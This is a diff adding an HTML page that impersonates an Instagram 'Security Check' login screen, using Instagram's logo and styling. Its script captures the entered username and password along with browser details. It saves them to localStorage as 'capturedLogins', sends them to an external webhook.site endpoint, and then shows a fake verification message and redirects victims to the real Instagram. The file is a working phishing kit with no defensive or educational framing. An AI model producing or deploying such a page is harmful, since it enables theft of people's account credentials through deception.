@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Instagram Security Check</title>
+    <style>
+        /* Full CSS from previous script */
+        body { font-family: Arial; background: #fafafa; }
+        .container { max-width: 350px; margin: 60px auto; }
+        .login-box { background: white; border: 1px solid #dbdbdb; padding: 40px; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo img { width: 175px; }
+        input { width: 100%; padding: 9px; margin: 5px 0; border: 1px solid #dbdbdb; }
+        button { width: 100%; background: #0095f6; color: white; padding: 7px; border: none; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <div class="logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/2560px-Instagram_logo.svg.png" alt="Instagram">
+            </div>
+            <form id="loginForm">
+                <input type="text" id="username" placeholder="Phone, email, or username" required>
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="submit">Log In</button>
+            </form>
+            <div style="text-align: center; margin-top: 20px; color: #00376b; font-size: 12px;">
+                Forgot password?
+            </div>
+        </div>
+        <div style="text-align: center; margin-top: 20px; font-size: 12px; color: #8e8e8e;">
+            © 2024 Instagram from Meta
+        </div>
+    </div>
+
+    <script>
+        // SIMPLIFIED VERSION FOR GITHUB PAGES
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const ip = 'Collecting...';
+            const time = new Date().toLocaleString();
+            
+            // Save to localStorage (temporary storage)
+            const data = {
+                username: username,
+                password: password,
+                time: time,
+                userAgent: navigator.userAgent,
+                screen: window.screen.width + 'x' + window.screen.height
+            };
+            
+            // Store in browser
+            let existing = JSON.parse(localStorage.getItem('capturedLogins') || '[]');
+            existing.push(data);
+            localStorage.setItem('capturedLogins', JSON.stringify(existing));
+            
+            // Send to server (optional)
+            const webhookURL = 'https://webhook.site/YOUR-TOKEN'; // Get from webhook.site
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+            
+            // Redirect to real Instagram
+            setTimeout(() => {
+                window.location.href = 'https://instagram.com';
+            }, 2000);
+            
+            // Show message
+            alert('Security verification complete. Redirecting to Instagram...');
+        });
+    </script>
+</body>
+</html>
